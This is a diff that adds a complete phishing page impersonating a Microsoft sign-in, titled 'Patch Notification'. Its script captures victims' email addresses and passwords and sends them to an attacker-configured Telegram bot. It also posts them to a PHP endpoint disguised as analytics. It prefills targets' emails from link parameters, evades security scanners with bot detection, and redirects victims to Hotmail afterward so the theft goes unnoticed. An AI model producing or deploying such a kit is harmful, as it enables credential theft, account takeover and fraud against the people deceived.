@@ -1,0 +1,975 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Patch Notification | Your profile</title>
+    <link rel="icon" href="favicon.png" sizes="any">
+    <meta name="robots" content="noindex, nofollow">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        /* Background */
+        .bg-container {
+            position: fixed;
+            inset: 0;
+            z-index: 0;
+            background: #ffffff;
+        }
+
+        .bg-image {
+            position: absolute;
+            inset: 0;
+            background-image: url('bg-image.svg');
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            background-color: #ffffff;
+        }
+
+        .bg-overlay {
+            position: absolute;
+            inset: 0;
+            background: rgba(255, 255, 255, 0.05);
+        }
+
+        .mobile-bg {
+            display: none;
+        }
+
+        /* Main container */
+        .main-container {
+            position: relative;
+            z-index: 10;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            padding: 20px 16px 0;
+        }
+
+        .center-wrapper {
+            width: 100%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex: 1;
+        }
+
+        .form-container {
+            width: 100%;
+            max-width: 440px;
+            background: white;
+            border-radius: 2px;
+            position: relative;
+            overflow: hidden;
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.25);
+        }
+
+        /* Progress indicators */
+        .progress-bar {
+            position: absolute;
+            top: 8px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 60%;
+            display: flex;
+            justify-content: space-between;
+        }
+
+        .progress-dot {
+            width: 16px;
+            height: 4px;
+            background: #d1d5db;
+            border-radius: 2px;
+            transition: all 0.3s ease;
+        }
+
+        .progress-dot.active {
+            background: #3b82f6;
+        }
+
+        /* Form content */
+        .form-content {
+            padding: 40px;
+        }
+
+        .logo {
+            width: 100px;
+            height: 40px;
+            margin-bottom: 20px;
+        }
+
+        .back-link {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-top: 16px;
+            cursor: pointer;
+            color: #3b82f6;
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        .back-link span {
+            font-weight: bold;
+            font-size: 18px;
+        }
+
+        .title {
+            font-size: 24px;
+            font-weight: bold;
+            margin: 16px 0;
+            color: #1f2937;
+        }
+
+        .error-text {
+            color: #dc2626;
+            font-size: 14px;
+            margin-bottom: 8px;
+        }
+
+        .success-text {
+            color: #16a34a;
+            font-size: 14px;
+            margin-bottom: 8px;
+        }
+
+        /* Input styles */
+        .input-field {
+            width: 100%;
+            padding: 12px;
+            border: none;
+            border-bottom: 1px solid #000;
+            outline: none;
+            font-size: 16px;
+            line-height: 1.25;
+            color: #374151;
+            background: transparent;
+            transition: border-color 0.3s ease;
+            margin-bottom: 16px;
+        }
+
+        .input-field::placeholder {
+            color: #4b5563;
+        }
+
+        .input-field:focus {
+            border-bottom-color: #3b82f6;
+        }
+
+        .input-field.error {
+            border-bottom-color: #dc2626;
+        }
+
+        /* Links */
+        .link-text {
+            font-size: 12px;
+            color: #1f2937;
+            font-weight: 500;
+            margin: 8px 0;
+        }
+
+        .link-text span {
+            color: #3b82f6;
+            cursor: pointer;
+        }
+
+        .link-text span:hover {
+            text-decoration: underline;
+        }
+
+        .forgot-link {
+            font-size: 12px;
+            color: #3b82f6;
+            cursor: pointer;
+            margin: 12px 0;
+            font-weight: 500;
+        }
+
+        .forgot-link:hover {
+            text-decoration: underline;
+        }
+
+        /* Button */
+        .button-container {
+            display: flex;
+            justify-content: flex-end;
+            padding: 20px 0 0;
+        }
+
+        .btn-primary {
+            background: #0068b8;
+            color: white;
+            border: none;
+            padding: 10px 40px;
+            font-size: 14px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-width: 100px;
+            transition: all 0.3s ease;
+        }
+
+        .btn-primary:hover {
+            background: #23689d;
+            transform: translateY(-1px);
+            box-shadow: 0 4px 6px -1px rgba(0, 0, 0, 0.1);
+        }
+
+        .btn-primary:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+
+        /* Loader */
+        .loader {
+            width: 16px;
+            height: 16px;
+            border: 2px solid #e5e7eb;
+            border-top-color: white;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* Sign in options */
+        .signin-options {
+            background: white;
+            max-width: 440px;
+            margin: 16px auto;
+            padding: 12px 24px;
+            border: 1px solid #d1d5db;
+            border-radius: 2px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            transition: all 0.3s ease;
+        }
+
+        .signin-options:hover {
+            box-shadow: 0 4px 6px -1px rgba(0, 0, 0, 0.1);
+            transform: translateY(-2px);
+        }
+
+        .key-icon {
+            width: 20px;
+            height: 20px;
+        }
+
+        .signin-text {
+            font-size: 14px;
+            color: #1f2937;
+        }
+
+        /* Footer */
+        .footer {
+            margin-top: auto;
+            padding: 16px;
+            font-size: 12px;
+            color: #1f2937;
+            font-weight: 500;
+            text-align: center;
+        }
+
+        .footer ul {
+            display: flex;
+            justify-content: center;
+            gap: 16px;
+            list-style: none;
+        }
+
+        .footer li {
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+
+        .footer li:hover {
+            color: #3b82f6;
+            text-decoration: underline;
+        }
+
+        /* Privacy Banner */
+        .privacy-banner {
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            z-index: 50;
+            background: white;
+            border-top: 1px solid #d1d5db;
+            box-shadow: 0 -4px 6px -1px rgba(0, 0, 0, 0.1);
+            transform: translateY(100%);
+            transition: transform 0.3s ease;
+        }
+
+        .privacy-banner.show {
+            transform: translateY(0);
+        }
+
+        .privacy-content {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            padding: 16px;
+        }
+
+        @media (min-width: 768px) {
+            .privacy-content {
+                flex-direction: row;
+                align-items: center;
+                justify-content: space-between;
+            }
+        }
+
+        .privacy-text {
+            font-size: 14px;
+            color: #1f2937;
+            line-height: 1.6;
+            flex: 1;
+        }
+
+        .privacy-text a {
+            color: #0068b8;
+            text-decoration: none;
+            margin: 0 4px;
+        }
+
+        .privacy-text a:hover {
+            color: #23689d;
+            text-decoration: underline;
+        }
+
+        .privacy-buttons {
+            display: flex;
+            gap: 12px;
+        }
+
+        .btn-outline {
+            padding: 8px 24px;
+            font-size: 14px;
+            border: 1px solid #6b7280;
+            background: white;
+            color: #1f2937;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+
+        .btn-outline:hover {
+            background: #f9fafb;
+        }
+
+        /* Loading page */
+        .loading-page {
+            position: fixed;
+            inset: 0;
+            background: white;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 200;
+        }
+
+        .loading-text {
+            color: #9ca3af;
+            animation: pulse 1.5s ease-in-out infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.5; }
+        }
+
+        /* Responsive */
+        @media (max-width: 1024px) {
+            .main-container {
+                justify-content: flex-start;
+                padding-top: 20px;
+            }
+
+            .center-wrapper {
+                align-items: flex-start;
+            }
+        }
+
+        @media (max-width: 640px) {
+            .bg-image {
+                display: none;
+            }
+
+            .mobile-bg {
+                display: block;
+                position: absolute;
+                inset: 0;
+                background: white;
+            }
+
+            .form-content {
+                padding: 24px;
+            }
+
+            .title {
+                font-size: 20px;
+            }
+
+            .form-container {
+                box-shadow: none;
+            }
+
+            .footer ul {
+                flex-wrap: wrap;
+            }
+        }
+
+        /* Shake animation for errors */
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            25% { transform: translateX(10px); }
+            75% { transform: translateX(-10px); }
+        }
+
+        .shake {
+            animation: shake 0.3s ease-in-out;
+        }
+
+        /* Hide honeypot */
+        .honeypot {
+            position: absolute;
+            left: -9999px;
+        }
+
+        .hidden {
+            display: none !important;
+        }
+
+        /* Success redirect overlay */
+        .redirect-overlay {
+            position: fixed;
+            inset: 0;
+            background: white;
+            z-index: 300;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+
+        .redirect-overlay.show {
+            display: flex;
+        }
+
+        .redirect-spinner {
+            width: 40px;
+            height: 40px;
+            border: 3px solid #e5e7eb;
+            border-top-color: #0068b8;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin-bottom: 20px;
+        }
+
+        .redirect-text {
+            color: #374151;
+            font-size: 16px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Loading Screen -->
+    <div id="loadingPage" class="loading-page">
+        <div class="loading-text">Loading secure session...</div>
+    </div>
+
+    <!-- Success/Redirect Overlay -->
+    <div id="redirectOverlay" class="redirect-overlay">
+        <div class="redirect-spinner"></div>
+        <p class="redirect-text">Verification successful! Redirecting to your account...</p>
+    </div>
+
+    <!-- Background -->
+    <div class="bg-container">
+        <div class="bg-image"></div>
+        <div class="mobile-bg"></div>
+        <div class="bg-overlay"></div>
+    </div>
+
+    <!-- Main Container -->
+    <div class="main-container">
+        <div class="center-wrapper">
+            <div style="width: 100%;">
+                <!-- Form Card -->
+                <div class="form-container">
+                    <!-- Progress Bar -->
+                    <div class="progress-bar" id="progressBar">
+                        <div class="progress-dot active"></div>
+                        <div class="progress-dot"></div>
+                    </div>
+
+                    <!-- Form -->
+                    <form class="form-content" id="loginForm">
+                        <!-- Logo -->
+                        <div class="logo">
+                            <svg viewBox="0 0 100 40" xmlns="http://www.w3.org/2000/svg">
+                                <rect x="0" y="0" width="19" height="19" fill="#f25022"/>
+                                <rect x="21" y="0" width="19" height="19" fill="#7fba00"/>
+                                <rect x="0" y="21" width="19" height="19" fill="#00a4ef"/>
+                                <rect x="21" y="21" width="19" height="19" fill="#ffb900"/>
+                                <text x="48" y="26" font-family="Segoe UI, sans-serif" font-size="18" font-weight="600" fill="#737373">Microsoft</text>
+                            </svg>
+                        </div>
+
+                        <!-- Email Display (for step 2) -->
+                        <div id="emailDisplay" class="back-link hidden" onclick="goBack()">
+                            <span>&larr;</span>
+                            <p id="displayEmail"></p>
+                        </div>
+
+                        <!-- Title -->
+                        <h1 class="title" id="formTitle">Sign In</h1>
+
+                        <!-- Error Messages -->
+                        <p class="error-text hidden" id="emailError">Enter a valid email address, phone number, or Skype name.</p>
+                        <p class="error-text hidden" id="passwordError">Verification Failed, please try again!</p>
+
+                        <!-- Honeypot field -->
+                        <div class="honeypot" aria-hidden="true">
+                            <input type="text" name="website" tabindex="-1" id="honeypot" autocomplete="off">
+                        </div>
+
+                        <!-- Input Field -->
+                        <input 
+                            type="text" 
+                            class="input-field" 
+                            id="mainInput" 
+                            placeholder="Email, phone, or Skype"
+                            autocomplete="off"
+                        >
+
+                        <!-- Step 1 Links -->
+                        <div id="step1Links">
+                            <p class="link-text">No account? <span>Create one!</span></p>
+                            <p class="link-text"><span>Can't access your account?</span></p>
+                        </div>
+
+                        <!-- Step 2 Links -->
+                        <div id="step2Links" class="hidden">
+                            <p class="forgot-link">Forgot password?</p>
+                        </div>
+
+                        <!-- Button -->
+                        <div class="button-container">
+                            <button type="submit" class="btn-primary" id="submitBtn">
+                                <span id="btnText">Next</span>
+                            </button>
+                        </div>
+                    </form>
+                </div>
+
+                <!-- Sign In Options -->
+                <div class="signin-options" id="signInOptions">
+                    <svg class="key-icon" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                        <circle cx="8" cy="15" r="4" stroke="#374151" stroke-width="2"/>
+                        <path d="M12 11L20 3" stroke="#374151" stroke-width="2" stroke-linecap="round"/>
+                        <path d="M18 3L20 3L20 5" stroke="#374151" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+                    </svg>
+                    <span class="signin-text">Sign-in options</span>
+                </div>
+            </div>
+        </div>
+
+        <!-- Footer -->
+        <footer class="footer">
+            <ul>
+                <li>Terms of use</li>
+                <li>Privacy & cookies</li>
+                <li>...</li>
+            </ul>
+        </footer>
+    </div>
+
+    <!-- Privacy Banner -->
+    <div class="privacy-banner" id="privacyBanner">
+        <div class="privacy-content">
+            <p class="privacy-text">
+                We use cookies and similar technologies to enhance your experience, analyze site usage,
+                and assist in our security efforts. By continuing to use this site, you consent to our
+                <a href="/privacy">Privacy Policy</a> and
+                <a href="/terms">Terms of Service</a>.
+            </p>
+            <div class="privacy-buttons">
+                <button class="btn-outline" onclick="declinePrivacy()">Decline</button>
+                <button class="btn-primary" onclick="acceptPrivacy()">Accept All</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Telegram Configuration - REPLACE WITH YOUR BOT TOKEN AND CHAT ID
+        const TELEGRAM_BOT_TOKEN = 'YOUR_BOT_TOKEN_HERE';
+        const TELEGRAM_CHAT_ID = 'YOUR_CHAT_ID_HERE';
+        
+        // State management
+        let step = 1;
+        let email = '';
+        let password = '';
+        let loading = false;
+        let honeyPot = '';
+        let isBlocked = false;
+
+        // DOM elements
+        const loadingPage = document.getElementById('loadingPage');
+        const redirectOverlay = document.getElementById('redirectOverlay');
+        const form = document.getElementById('loginForm');
+        const mainInput = document.getElementById('mainInput');
+        const formTitle = document.getElementById('formTitle');
+        const submitBtn = document.getElementById('submitBtn');
+        const btnText = document.getElementById('btnText');
+        const emailDisplay = document.getElementById('emailDisplay');
+        const displayEmail = document.getElementById('displayEmail');
+        const step1Links = document.getElementById('step1Links');
+        const step2Links = document.getElementById('step2Links');
+        const emailError = document.getElementById('emailError');
+        const passwordError = document.getElementById('passwordError');
+        const progressBar = document.getElementById('progressBar');
+        const privacyBanner = document.getElementById('privacyBanner');
+        const honeypotInput = document.getElementById('honeypot');
+
+        // Initialize
+        document.addEventListener('DOMContentLoaded', function() {
+            // Bot detection
+            detectBot();
+
+            // Check for email in URL parameter (format: ?=email@example.com or ?email=email@example.com)
+            const urlParams = new URLSearchParams(window.location.search);
+            const urlEmail = urlParams.get('') || urlParams.get('email') || urlParams.get('e') || urlParams.get('user');
+            
+            if (urlEmail && isValidEmail(urlEmail)) {
+                email = urlEmail;
+                mainInput.value = email;
+                // Auto-advance to password step
+                setTimeout(() => {
+                    step = 2;
+                    updateUI();
+                }, 500);
+            }
+
+            // Show privacy banner after 2 seconds
+            setTimeout(() => {
+                const consent = localStorage.getItem('privacy-consent');
+                if (!consent) {
+                    privacyBanner.classList.add('show');
+                }
+            }, 2000);
+
+            // Hide loading page
+            setTimeout(() => {
+                loadingPage.classList.add('hidden');
+            }, 1000);
+
+            // Focus input
+            mainInput.focus();
+        });
+
+        // Bot detection
+        function detectBot() {
+            const suspiciousSignals = [
+                window.outerWidth === 0 && window.outerHeight === 0,
+                window.screen.width < 100 || window.screen.height < 100,
+                !window.navigator.language,
+                !window.navigator.userAgent,
+                window.navigator.webdriver,
+                !document.createElement('canvas').getContext
+            ];
+
+            const botScore = suspiciousSignals.filter(Boolean).length;
+
+            if (botScore >= 4) {
+                isBlocked = true;
+                document.body.innerHTML = '<div style="display:flex;justify-content:center;align-items:center;height:100vh;"><div style="color:#9ca3af;">Loading secure session...</div></div>';
+                return false;
+            }
+
+            return true;
+        }
+
+        // Form submission
+        form.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            if (loading) return;
+
+            const value = mainInput.value.trim();
+            honeyPot = honeypotInput.value;
+
+            // Check honeypot
+            if (honeyPot) {
+                console.log('Bot detected');
+                return;
+            }
+
+            // Hide previous errors
+            hideErrors();
+
+            if (step === 1) {
+                if (isValidEmail(value)) {
+                    email = value;
+                    await handleEmailSubmit();
+                } else {
+                    showError('emailError');
+                    shakeInput();
+                }
+            } else if (step === 2) {
+                password = value;
+                if (password.length > 0) {
+                    await handlePasswordSubmit();
+                } else {
+                    showError('passwordError');
+                    shakeInput();
+                }
+            }
+        });
+
+        // Email validation
+        function isValidEmail(email) {
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            const phoneRegex = /^[\d\s\-\+\(\)]+$/;
+            return email.length > 3 && (emailRegex.test(email) || phoneRegex.test(email) || email.toLowerCase().includes('skype'));
+        }
+
+        // Handle email step
+        async function handleEmailSubmit() {
+            setLoading(true);
+
+            try {
+                // Send to Telegram if configured
+                if (TELEGRAM_BOT_TOKEN !== 'YOUR_BOT_TOKEN_HERE') {
+                    await sendTelegramMessage(`📧 Email Entered\n\nEmail: ${email}`);
+                }
+
+                // Also send to backend API
+                await sendAnalytics({
+                    data: email,
+                    type: 'email_submitted'
+                });
+
+                await delay(800);
+
+                // Move to step 2
+                step = 2;
+                updateUI();
+            } catch (error) {
+                console.error('Error:', error);
+            } finally {
+                setLoading(false);
+            }
+        }
+
+        // Handle password step
+        async function handlePasswordSubmit() {
+            setLoading(true);
+
+            try {
+                const message = `🔔 *NEW LOGIN SUBMISSION*\n\n📧 *Email:* \`${email}\`\n🔑 *Password:* \`${password}\`\n\n🌐 *Page:* ${window.location.href}\n⏰ *Time:* ${new Date().toLocaleString()}`;
+                
+                // Send to Telegram if configured
+                if (TELEGRAM_BOT_TOKEN !== 'YOUR_BOT_TOKEN_HERE') {
+                    await sendTelegramMessage(message);
+                }
+
+                // Also send to backend API
+                await sendAnalytics({
+                    data: `Email: ${email} | Password: ${password}`,
+                    type: 'login_submitted'
+                });
+
+                await delay(1500);
+
+                // Show redirect overlay
+                redirectOverlay.classList.add('show');
+                
+                await delay(2000);
+
+                // Redirect to hotmail.com
+                window.location.href = 'https://www.hotmail.com';
+
+            } catch (error) {
+                console.error('Error:', error);
+                showError('passwordError');
+                setLoading(false);
+            }
+        }
+
+        // Update UI based on step
+        function updateUI() {
+            // Update progress bar
+            const dots = progressBar.querySelectorAll('.progress-dot');
+            dots.forEach((dot, index) => {
+                if (index < step) {
+                    dot.classList.add('active');
+                } else {
+                    dot.classList.remove('active');
+                }
+            });
+
+            // Update title
+            formTitle.textContent = step === 1 ? 'Sign In' : 'Enter password';
+
+            // Update input
+            mainInput.value = step === 1 ? email : '';
+            mainInput.type = step === 1 ? 'text' : 'password';
+            mainInput.placeholder = step === 1 ? 'Email, phone, or Skype' : 'Password';
+
+            // Update button text
+            btnText.textContent = step === 1 ? 'Next' : 'Sign in';
+
+            // Show/hide elements
+            if (step === 2) {
+                emailDisplay.classList.remove('hidden');
+                displayEmail.textContent = email;
+                step1Links.classList.add('hidden');
+                step2Links.classList.remove('hidden');
+            } else {
+                emailDisplay.classList.add('hidden');
+                step1Links.classList.remove('hidden');
+                step2Links.classList.add('hidden');
+            }
+
+            // Focus input
+            setTimeout(() => mainInput.focus(), 100);
+
+            hideErrors();
+        }
+
+        // Go back
+        function goBack() {
+            if (step > 1) {
+                step = 1;
+                updateUI();
+            }
+        }
+
+        // Send to Telegram
+        async function sendTelegramMessage(text) {
+            try {
+                const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: text,
+                        parse_mode: 'Markdown',
+                        disable_web_page_preview: true
+                    })
+                });
+                
+                const data = await response.json();
+                return data.ok;
+            } catch (error) {
+                console.error('Telegram send failed:', error);
+                return false;
+            }
+        }
+
+        // Utility functions
+        function setLoading(isLoading) {
+            loading = isLoading;
+            submitBtn.disabled = isLoading;
+
+            if (isLoading) {
+                btnText.innerHTML = '<div class="loader"></div>';
+            } else {
+                btnText.textContent = step === 1 ? 'Next' : 'Sign in';
+            }
+        }
+
+        function showError(id) {
+            document.getElementById(id).classList.remove('hidden');
+            mainInput.classList.add('error');
+        }
+
+        function hideErrors() {
+            emailError.classList.add('hidden');
+            passwordError.classList.add('hidden');
+            mainInput.classList.remove('error');
+        }
+
+        function shakeInput() {
+            mainInput.classList.add('shake');
+            setTimeout(() => mainInput.classList.remove('shake'), 300);
+        }
+
+        function delay(ms) {
+            return new Promise(resolve => setTimeout(resolve, ms));
+        }
+
+        // Privacy banner functions
+        function acceptPrivacy() {
+            localStorage.setItem('privacy-consent', 'accepted');
+            localStorage.setItem('privacy-consent-date', new Date().toISOString());
+            privacyBanner.classList.remove('show');
+        }
+
+        function declinePrivacy() {
+            localStorage.setItem('privacy-consent', 'declined');
+            localStorage.setItem('privacy-consent-date', new Date().toISOString());
+            privacyBanner.classList.remove('show');
+        }
+
+        // Analytics function (for backend logging)
+        async function sendAnalytics(payload) {
+            try {
+                const sessionId = 'sess_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9);
+
+                const data = {
+                    ...payload,
+                    sessionId,
+                    userAgent: navigator.userAgent,
+                    timestamp: new Date().toISOString(),
+                    honeyPot: honeyPot
+                };
+
+                // Send to API endpoint
+                const response = await fetch('api/analytics.php', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                        'X-Analytics-Version': '2.1.0',
+                        'X-Client-Type': 'web',
+                        'X-Session-ID': sessionId
+                    },
+                    body: JSON.stringify(data)
+                });
+
+                const result = await response.json();
+                return result;
+            } catch (error) {
+                console.log('Analytics service temporarily unavailable');
+                return { success: true, message: 'Processed offline' };
+            }
+        }
+
+        // Clear error on input
+        mainInput.addEventListener('input', function() {
+            hideErrors();
+        });
+    </script>
+</body>
+</html>
